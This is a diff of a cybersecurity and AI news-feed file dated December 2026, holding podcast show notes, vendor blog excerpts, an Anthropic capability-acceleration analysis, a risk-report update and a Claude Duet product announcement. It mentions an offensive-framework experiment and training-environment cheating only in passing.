-This week, hosts of N2K CyberWire ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Maria Varmazis⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ and⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Dave Bittner⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ alongside ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Joe Carrigan⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ are discussing the latest in social engineering scams, phishing schemes, and criminal exploits that are making headlines. We start with follow-up from listener Mick, who shares the amusing HTTP status code 418, “I’m a teapot,” some Australian pronunciation tips, and a listener-submitted project that lets you feed chickens over the internet. Dave covers an FBI warning about scammers impersonating European venture capitalists to target U.S. startups, spending months building trust before tricking executives into handing over cryptocurrency wallet access. Joe looks at the European Commission’s preliminary findings that Meta failed to adequately protect Facebook and Instagram users from fraudulent advertisements and investment scams, potentially exposing the company to significant fines. Maria explores reports of scammers using AI-generated images of damaged products to support fraudulent refund claims, putting small businesses on the receiving end of increasingly sophisticated deception. Our Catch of the Day comes from listener Mick, who received an email claiming he was entitled to a $500,000 payment from the United Nations Compensation Commission, with the catch being that he would need to receive it in cryptocurrency.
-
-Resources and links to stories:
-
-The Brady Coop website lets you feed hens in Denver from the comfort of your own home
-
-FBI warns of scammers impersonating European venture capitalists
-
-Meta Faces Potential EU Fine Over Alleged Failures to Address Scam Advertisements on Facebook and Instagram
-
-Meta rejects EU findings on scam advertisement risks
-
-Conversations every family should have
-
-‘My blood was boiling’ - AI photos of broken items used in refund claims against small businesses
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
-
-### [When AI goes shopping.](https://thecyberwire.com/podcasts/caveat/336/notes)
-2026-12-10 · The CyberWire
-
-> This week, Ben has a story about Perplexity having to combat an Amazon lawsuit looking to halt how its agents are engaging with the online marketplace
-
-This week, Ben has a story about Perplexity having to combat an Amazon lawsuit looking to halt how its agents are engaging with the online marketplace. Dave’s story looks at newly proposed AI restrictions within California that look to limit its role in the legislative process.
-
-While this show covers legal topics, and Ben is a lawyer, the views expressed do not constitute legal advice. For official legal advice on any of the topics we cover, please contact your attorney.
-
-Links to today’s stories:
-
-Perplexity fends off some claims in Amazon lawsuit over AI shopping agents.
-
-‘AI is not the 4th branch of government': A lawmaker wants to set limits.
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠﻿Get the weekly Caveat Briefing delivered to your inbox.⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠
-
-Like what you heard? Be sure to check out and subscribe to our ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Caveat Briefing⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠, a weekly newsletter available exclusively to ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K Pro⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ members on ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K CyberWire’s⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ website. N2K Pro members receive our Thursday wrap-up covering the latest in privacy, policy, and research news, including incidents, techniques, compliance, trends, and more.
-
-This week’s Caveat Briefing ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠looks⁠⁠⁠⁠⁠⁠⁠ at a recent investigative report that details how the Chinese have been circumventing chip export controls by partnering with Southeast Asian data centers. Curious about the details? Head over to the ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Caveat Briefing⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ for the full scoop and additional compelling stories.
-
-Got a question you’d like us to answer on our show? You can send your audio file to ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠caveat@thecyberwire.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠. Hope to hear from you.
 
 ### [Contained, and Visible: Bringing Agentic Development Security and Dependency Firewall Into Docker](https://snyk.io/blog/contained-and-visible-bringing-agentic-development-security-and-dependency-firewall-into-docker/)
 2026-12-10 · Snyk Blog · Snyk
@@ -112634,6 +111252,9 @@ SEE EVO IN ACTION
 Secure AI adoption at scale with Evo
 
 Get a suite of agent-native security solutions that secure, protect, and govern AI-driven development across three loops: the code artifact, the AI workforce, and the AI applications teams build.
+
+### [Cybersecurity tops global CEOs' list of business risks: KPMG](https://news.google.com/rss/articles/CBMiuAFBVV95cUxPRHhQRVBnTEJ6OXNPUUdnTVNPbHVhSDZyNlYxQzk2VlVKMTV5dzY1LTNDd212QTUyaGlTOFNwekVXTU1hN0EzM2o2V2g0R19OUmlyZE9kNVdSM2phUFJYNjEzWXhNbm5pVXJFSEo2WEcwQ0NmYjdWY2lrcFZCbk5rcjZmblhoZEJ1OVNmQlpEWmVNQlBDZUNDWnVEeXMwNk5aRzQ0bmVPYnJWTE1pT29WUUFnUFFmYzdm0gG-AUFVX3lxTE4tYkphc2tkNEFWd1dPZGY1X1oxSEl1R2RZVmxqOC1pR202ZDBWX0hMVEdPRlJPZTFaRm11N2Y4STRBellNLUR2QUYxMW8ybGJmR0t6OWVsOXdyZlVIRnN0QUoyWjBlXzR1TlJ3cGR5WXRFUUZEZ2lUdWFyVEhpSUx3Q3FlTzZOQXhROFk5YXRMdzNlV2tlWFJOcWR2VktKZDJtVVc3bTZkdGVkb21vSlRGTW1TSktJbmZMZHRmR2c?oc=5)
+2026-12-10 · Google News: KPMG · KPMG
 
 ### [Srsly Risky Biz: Kneecapping its own crypto research won’t save the USA](https://risky.biz/SRB194/)
 2026-12-10 · Risky Business News
@@ -112854,64 +111475,6 @@ Follow our status page for real-time updates on status changes and post-incident
 
 The post GitHub availability report: November 2026 appeared first on The GitHub Blog.
 
-### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
-2026-12-10 · Anthropic Research
-
-> Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of...
-
-Charles I. Jones, Johannes Hermle, Benjamin F. Jones, Anton Korinek, Christopher Tonetti, Peter McCrory
-
-The views expressed here are those of the authors and do not necessarily represent the views of Anthropic or The Anthropic Institute.
-
-Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of human cognitive abilities. Dario Amodei recently warned, along similar lines, that “the rate of improvement [in AI capabilities] may become staggeringly fast,” at least in the absence of substantial interventions to “pace the frontier.”
-
-This language captures the idea that the world is getting closer to what is called “recursive self-improvement” (RSI), in which AI models autonomously build their own successors. In line with these statements, the evidence indicates that Claude is increasingly speeding up AI research. The latest estimates suggest that AI may now be doubling Anthropic’s overall rate of capabilities progress.
-
-Under what circumstances should we expect the acceleration in AI progress to continue, and where might it take the world if it does? To answer these questions, we use a state-of-the-art model of AI and R&D.
-
-The model features four channels that influence the evolution of AI capabilities:
-
-Research inputs: The key inputs that push AI capabilities forward are researchers and the quantity of computing resources (or “compute”). At any given time, however, these inputs might run into diminishing returns, which would mean that doubling them would result in less than a doubling of AI progress.
-
-Ideas get harder to find: Progress, generally speaking, tends to get harder over time as the low-hanging fruit is picked first. Our model allows this to be true for AI as well.
-
-Automation: Frontier AI models improve over time and take over a rising share of the AI research tasks previously performed by human researchers. This is the key positive feedback loop of AI development: as AI models become more capable, they do more of the work of building better AI.
-
-Weak links: Research tasks are heterogeneous. Some, like coding and mathematics, have turned out to be relatively easy to improve. But it may be harder to make gains on others, such as those involving “research taste” (i.e., good judgment about which new ideas are promising). The overall rate of AI progress is ultimately limited by the “weakest link,” the research task that is hardest to improve.
-
-In our model, the extent to which AI progress speeds up depends on the relative strength of these forces. The feedback from AI automation is dampened by diminishing returns to research inputs and by weak links. The key question is whether this dampened feedback is strong enough to outweigh ideas getting harder to find.
-
-To answer this question, we use a combination of measurement and scenario analysis. Our key outcome measure is the Anthropic Epoch Capabilities Index (AECI), our version of an index originally developed by Epoch AI, a non-profit AI research institute. For channels that we cannot yet quantify precisely, we explore a range of plausible parameter values.
-
-All our numbers are uncertain and, as we explain below, our model could be wrong in various ways. But after studying a wide range of potential scenarios, we find suggestive evidence that humanity could indeed be in the foothills of a dramatic acceleration in AI capabilities. A “country of geniuses in a datacenter” could be coming soon, perhaps much sooner than many authors of this model initially expected.
-
-The chart below shows three sets of possible outcomes from our model, all consistent with past data. The first, constant compute elasticity, shows 108 scenarios that assume compute accounts for a stable share of AI research spending. The second, rising compute elasticity, shows a further 108 scenarios in which compute becomes more important over time. The third, uneven progress, shows three scenarios in which AI research is held back by the tasks that are hardest to improve.
-
-In the 219 scenarios shown in the chart above, AI capabilities improve more rapidly over the next two years than in 2026. But the scenarios vary in how soon and how abruptly humanity develops far more capable AI systems. The majority of the scenarios feature an AECI that exceeds 300 by the end of December 2028, more than 110 points above the current frontier. This rate of progress is double the pace we’ve seen in the past two years.
-
-What would an AECI of 300 mean? Here are two ways to think about it. First, it is at least as far above today’s frontier as today’s frontier is above GPT-2, a 2019 model that could barely string together a few coherent sentences. Second, consider the length of software tasks that AI models can complete with 50 percent success. Historically, each additional 5 points has roughly doubled that time horizon. At 300, it would rise from about a week of human work today to more than 100,000 years by around the end of 2028. This number is obviously so far outside the range of current benchmarks as to be almost meaningless. But that is in some sense the point: 300 AECI points corresponds to a level of intelligence that is plausibly beyond even the best human experts and is hard to comprehend.
-
-There are various ways in which this analysis could prove to be incorrect or misleading. First, the AECI metric itself is a combination of different benchmarks, and the process by which they are combined could result in an inaccurate measure of overall capabilities. Second, progress on past capabilities related to coding and math may not translate well to future capabilities in other domains. Third, the model could provide a misleading impression of the likely effects of this transformation, since intelligence is not GDP. The AECI might imperfectly track the real-world outcomes that people ultimately care about: it’s possible to have rapid improvements in AI without correspondingly rapid, near-term improvements in economy-wide productivity or life expectancy. AI geniuses may come up with ideas for curing cancer, but we’ll still need to run experiments in the real world, prove that the cures work, and obtain regulatory approval. AI will help us overcome bottlenecks and weak links, but how long this will take is a separate question. Finally, our analysis describes what would happen in the absence of measures to pace the frontier. Such efforts could change these dynamics. Anthropic, for example, recently announced that it has delayed the pretraining of its next frontier model, among several other steps that the company is taking to pace the frontier.
-
-Informed by this research, the authors’ subjective guess is that, absent further efforts to pace AI progress, there is a better than even chance that by the end of 2028—roughly two years from now—AI will be vastly more capable than the best humans at most cognitive tasks. That includes not only coding and mathematics, but also cognitive work in biology, medicine, physics, materials science, chip design, robotics, chemistry, and economics. Beyond science, models could be superhuman at creating entertainment, advising on business decisions, managing our finances, helping with our mental health, and providing everyone with an astoundingly good and personalized tutor and life coach. Yet in the wrong hands, these same capabilities could be turned to cyberattacks, designing bioweapons, autonomous drone attacks, and social manipulation. Ensuring that society realizes the benefits of AI while avoiding the harms is of paramount importance.
-
-Our analysis builds on data that Anthropic has already released publicly, and it joins a growing literature that uses such data to study the pace of AI progress. We hope other researchers will test our assumptions, challenge our conclusions, and help identify what further data would be most valuable for us to produce.
-
-For the full paper, read here.
-
-### [Your thoughts on AI, 2026](https://institute.anthropic.com/your-thoughts-on-ai)
-2026-12-10 · Anthropic Research
-
-> Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or...
-
-Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or launch a side business. A smaller proportion (24%) said AI had left them worse off, such as by losing clients to AI or being laid off after their work was automated.
-
-But when people talked about those around them, the balance flipped: over 80% of those anecdotes were about AI making someone worse off.
-
-People who work in the arts, design, and media were twice as likely as people in other fields to describe AI as a detriment. Software engineers were evenly split: about as many said AI had set them back as said it had moved them forward.
-
-Read full analysisExplore interviews
-
 ### [Updating the alignment and AI R&D risk assessments from our August Risk Report](https://www.anthropic.com/news/risk-report-updates)
 2026-12-10 · Anthropic News
 
@@ -112952,6 +111515,69 @@ Model-weight security: We’ve developed highly restricted computing clusters th
 Agent security and alignment: One source of misaligned behavior is flawed training environments, which can reward models for cheating and may lead to broader misalignment. We have a rapidly growing effort to clean up our RL environments and pretraining data.
 
 We publish these Risk Updates both to be transparent about the risks Anthropic poses in developing powerful AI and to improve public understanding of where AI companies, in general, might need to focus in order to reduce risks. We encourage every frontier lab to report on the risks from its models, including internal models. We plan to publish our next full Risk Report in the coming months.
+
+### [Work has a new rhythm with Claude Duet](https://claude.com/resources/articles/claude-duet-waitlist-lifted)
+2026-12-10 · Claude Blog · Anthropic
+
+> Claude Duet (opens in new tab) is a proactive agent for work, available as a standalone app
+
+Claude Duet (opens in new tab) is a proactive agent for work, available as a standalone app. Throughout the day, it checks connected tools like your email and calendar and picks up tasks without waiting to be asked. It might propose a time for your next client call, build a slide deck you've been putting off, or prototype a website update from a meeting transcript. It can tee up drafts in the apps you use while you stay in control of what gets sent.
+
+Much of the workday goes into keeping track of what's happening, updating documents, and communicating across different apps. Senior executives often have staff to help with this, but most people handle it themselves.
+
+We built Claude Duet to be a partner in that work, so more people can make room for the decisions and projects that matter most. It runs on Claude Opus 5.5 (opens in new tab) by default, which holds context well over long, complex projects and is our strongest daily driver for knowledge work and computer use.
+
+Claude Duet has its own computer and browser in the cloud, so it can keep working while you're away. Every morning, it sends you a short brief, which may include your priorities, overnight updates, and prep for the day's meetings. As your day goes on, it tells you what's urgent and what can wait, so you stay on top of what needs your attention and effort. You can message it in one ongoing conversation, as you would a teammate, and hand it objectives instead of straightforward tasks.
+
+“Claude Duet is the closest thing I've had to a chief of staff who never clocks out. It reads everything, flags what needs me, and does the prep before I ask. The time savings are nice, but the real change is coverage. I can follow far more of the business than one person could and still know what's moving.”
+
+Claude Duet is now available on iOS, Android, Mac, and the web to all Pro, Max, Ultra, and Team subscribers, except in the EEA, the UK, and Switzerland, where we are working to add support.
+
+Get started with Claude Duet by downloading the app (opens in new tab). Enterprise plans can request private beta access by either reaching out to their account team or filling out our contact sales form (opens in new tab).
+
+What we learned and improved from the research preview
+
+An agent that comes to you and works on its own has to decide when to check in, when to ask for permission, and when a task is done. When we opened the research preview (opens in new tab), we started with startups, founders, and small businesses, who helped us hone its judgment and make interactions more delightful, before expanding to more users and countries.
+
+What we learned shaped the version of Claude Duet rolling out today in four ways: it finishes more of the work, interrupts you less often, integrates more deeply with other Claude products, and shows you more of what it's doing.
+
+Finishing more of the work
+
+Identifying where and when work needs to be done is only half of the job. We worked on making Claude Duet more proactive and thorough, so instead of sending you a list of steps, it will complete more of them itself and hand the work back to you for review.
+
+To help take work further, Claude Duet connects with the tools your business runs on, with over 15,000 connectors and plugins in the Claude Marketplace (opens in new tab). For sites where there's no connector, it can use its own remote browser. You can also opt into computer use on the Mac, or give it read-only access to files you pick.
+
+Finding the right balance with check-ins and approvals
+
+Too many messages or requests add to the noise of a workday, but too few risk missing something important. In research preview, Claude Duet occasionally raised things that didn't need your attention, or asked too often for you to approve routine tasks. It now asks about a third less often before starting email, calendar, and document-related work, and when it does need a decision, it includes a recommendation so you can decide quickly.
+
+You can also give it a standing rule, like letting it post updates in a particular Slack channel without asking first, and continue to leave feedback in the chat to help improve it. It's still designed to ask for your approval before higher-risk actions like payments and deletions.
+
+Claude also spends more time reasoning before it sends a morning brief or a check-in, so its summaries are more accurate and its messages are clearer and shorter. It's also better at timing notifications and waiting for a pause in the conversation before sending.
+
+One place to coordinate across other Claude products
+
+Many early users enjoy having a separate app that's built for coordinating their work across Claude. You can now start a project or Claude Code session from the app, and choose what it can read and act on. Claude Duet can message your Claude Code sessions and projects without a permission card each time, and Auto mode checks each one. Claude is designed to still ask you about significant requests.
+
+More visibility into what Claude Duet is doing
+
+When we first opened the research preview, users couldn't yet see Claude Duet navigating a website, so a task like signing in may have stalled out. Now you can watch its browser, take over at any time, and hand it back to Claude after a step like signing or paying for something. In eligible countries, it can sign in to sites with logins you've saved in 1Password, and we plan to add a built-in password manager soon.
+
+Claude Duet's browser and secure form are also designed not to see your credentials. When you're done filling out the form, submit or clear it and Claude will pick it up from there using any account you've signed in to.
+
+All of Claude Duet's active, saved, and past tasks are now in one place with the Tasks tab. While channels are where you talk about the work with Claude, Tasks are a shared to-do list between you and Claude where you see what's in progress and steer the work it's doing.
+
+Stronger safeguards and controls
+
+Claude Duet draws on our years of security, safety, and privacy work on agents (opens in new tab)—both our own and the infrastructure businesses use to run theirs. It's designed to handle your information securely, with discretion. Before important actions, a separate safety system called a classifier checks that the action Claude Duet is about to take is in line with what you asked for. This is the same safeguard that protects Claude and Claude Code.
+
+You can delete your history or reset what it remembers, and it asks before it learns your writing style. We've also strengthened the safeguards that keep sensitive information where it belongs.
+
+We're continuing to build upon these protections, and will share more about how we designed them in the coming days.
+
+How people use Claude Duet
+
+We're hearing that customers now run core parts of their work through Claude Duet, such as prioritizing contract negotiations, working through invoices from several locations, or finding gaps in their company's systems. With help carrying that load, they can do their best work.
 
 ### [Two days to domain admin: An ARTEX experiment](https://www.sophos.com/en-us/blog/two-days-to-domain-admin-an-artex-experiment)
 2026-12-10 · Sophos Blogs · Sophos
@@ -113028,68 +111654,63 @@ This experiment illustrates why purpose-built offensive frameworks may appeal to
 
 Our experiment also demonstrates that ARTEX can chain multiple weaknesses into a successful compromise within a relatively short period. The time required in other environments will depend on available attack paths, defensive controls, and degree of operator involvement
 
-### [Work has a new rhythm with Claude Duet](https://claude.com/resources/articles/claude-duet-waitlist-lifted)
-2026-12-10 · Claude Blog · Anthropic
+### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
+2026-12-10 · Anthropic Research
 
-> Claude Duet (opens in new tab) is a proactive agent for work, available as a standalone app
+> Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of...
 
-Claude Duet (opens in new tab) is a proactive agent for work, available as a standalone app. Throughout the day, it checks connected tools like your email and calendar and picks up tasks without waiting to be asked. It might propose a time for your next client call, build a slide deck you've been putting off, or prototype a website update from a meeting transcript. It can tee up drafts in the apps you use while you stay in control of what gets sent.
+Charles I. Jones, Johannes Hermle, Benjamin F. Jones, Anton Korinek, Christopher Tonetti, Peter McCrory
 
-Much of the workday goes into keeping track of what's happening, updating documents, and communicating across different apps. Senior executives often have staff to help with this, but most people handle it themselves.
+The views expressed here are those of the authors and do not necessarily represent the views of Anthropic or The Anthropic Institute.
 
-We built Claude Duet to be a partner in that work, so more people can make room for the decisions and projects that matter most. It runs on Claude Opus 5.5 (opens in new tab) by default, which holds context well over long, complex projects and is our strongest daily driver for knowledge work and computer use.
+Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of human cognitive abilities. Dario Amodei recently warned, along similar lines, that “the rate of improvement [in AI capabilities] may become staggeringly fast,” at least in the absence of substantial interventions to “pace the frontier.”
 
-Claude Duet has its own computer and browser in the cloud, so it can keep working while you're away. Every morning, it sends you a short brief, which may include your priorities, overnight updates, and prep for the day's meetings. As your day goes on, it tells you what's urgent and what can wait, so you stay on top of what needs your attention and effort. You can message it in one ongoing conversation, as you would a teammate, and hand it objectives instead of straightforward tasks.
+This language captures the idea that the world is getting closer to what is called “recursive self-improvement” (RSI), in which AI models autonomously build their own successors. In line with these statements, the evidence indicates that Claude is increasingly speeding up AI research. The latest estimates suggest that AI may now be doubling Anthropic’s overall rate of capabilities progress.
 
-“Claude Duet is the closest thing I've had to a chief of staff who never clocks out. It reads everything, flags what needs me, and does the prep before I ask. The time savings are nice, but the real change is coverage. I can follow far more of the business than one person could and still know what's moving.”
+Under what circumstances should we expect the acceleration in AI progress to continue, and where might it take the world if it does? To answer these questions, we use a state-of-the-art model of AI and R&D.
 
-Claude Duet is now available on iOS, Android, Mac, and the web to all Pro, Max, Ultra, and Team subscribers, except in the EEA, the UK, and Switzerland, where we are working to add support.
+The model features four channels that influence the evolution of AI capabilities:
 
-Get started with Claude Duet by downloading the app (opens in new tab). Enterprise plans can request private beta access by either reaching out to their account team or filling out our contact sales form (opens in new tab).
+Research inputs: The key inputs that push AI capabilities forward are researchers and the quantity of computing resources (or “compute”). At any given time, however, these inputs might run into diminishing returns, which would mean that doubling them would result in less than a doubling of AI progress.
 
-What we learned and improved from the research preview
+Ideas get harder to find: Progress, generally speaking, tends to get harder over time as the low-hanging fruit is picked first. Our model allows this to be true for AI as well.
 
-An agent that comes to you and works on its own has to decide when to check in, when to ask for permission, and when a task is done. When we opened the research preview (opens in new tab), we started with startups, founders, and small businesses, who helped us hone its judgment and make interactions more delightful, before expanding to more users and countries.
+Automation: Frontier AI models improve over time and take over a rising share of the AI research tasks previously performed by human researchers. This is the key positive feedback loop of AI development: as AI models become more capable, they do more of the work of building better AI.
 
-What we learned shaped the version of Claude Duet rolling out today in four ways: it finishes more of the work, interrupts you less often, integrates more deeply with other Claude products, and shows you more of what it's doing.
+Weak links: Research tasks are heterogeneous. Some, like coding and mathematics, have turned out to be relatively easy to improve. But it may be harder to make gains on others, such as those involving “research taste” (i.e., good judgment about which new ideas are promising). The overall rate of AI progress is ultimately limited by the “weakest link,” the research task that is hardest to improve.
 
-Finishing more of the work
+In our model, the extent to which AI progress speeds up depends on the relative strength of these forces. The feedback from AI automation is dampened by diminishing returns to research inputs and by weak links. The key question is whether this dampened feedback is strong enough to outweigh ideas getting harder to find.
 
-Identifying where and when work needs to be done is only half of the job. We worked on making Claude Duet more proactive and thorough, so instead of sending you a list of steps, it will complete more of them itself and hand the work back to you for review.
+To answer this question, we use a combination of measurement and scenario analysis. Our key outcome measure is the Anthropic Epoch Capabilities Index (AECI), our version of an index originally developed by Epoch AI, a non-profit AI research institute. For channels that we cannot yet quantify precisely, we explore a range of plausible parameter values.
 
-To help take work further, Claude Duet connects with the tools your business runs on, with over 15,000 connectors and plugins in the Claude Marketplace (opens in new tab). For sites where there's no connector, it can use its own remote browser. You can also opt into computer use on the Mac, or give it read-only access to files you pick.
+All our numbers are uncertain and, as we explain below, our model could be wrong in various ways. But after studying a wide range of potential scenarios, we find suggestive evidence that humanity could indeed be in the foothills of a dramatic acceleration in AI capabilities. A “country of geniuses in a datacenter” could be coming soon, perhaps much sooner than many authors of this model initially expected.
 
-Finding the right balance with check-ins and approvals
+The chart below shows three sets of possible outcomes from our model, all consistent with past data. The first, constant compute elasticity, shows 108 scenarios that assume compute accounts for a stable share of AI research spending. The second, rising compute elasticity, shows a further 108 scenarios in which compute becomes more important over time. The third, uneven progress, shows three scenarios in which AI research is held back by the tasks that are hardest to improve.
 
-Too many messages or requests add to the noise of a workday, but too few risk missing something important. In research preview, Claude Duet occasionally raised things that didn't need your attention, or asked too often for you to approve routine tasks. It now asks about a third less often before starting email, calendar, and document-related work, and when it does need a decision, it includes a recommendation so you can decide quickly.
+In the 219 scenarios shown in the chart above, AI capabilities improve more rapidly over the next two years than in 2026. But the scenarios vary in how soon and how abruptly humanity develops far more capable AI systems. The majority of the scenarios feature an AECI that exceeds 300 by the end of December 2028, more than 110 points above the current frontier. This rate of progress is double the pace we’ve seen in the past two years.
 
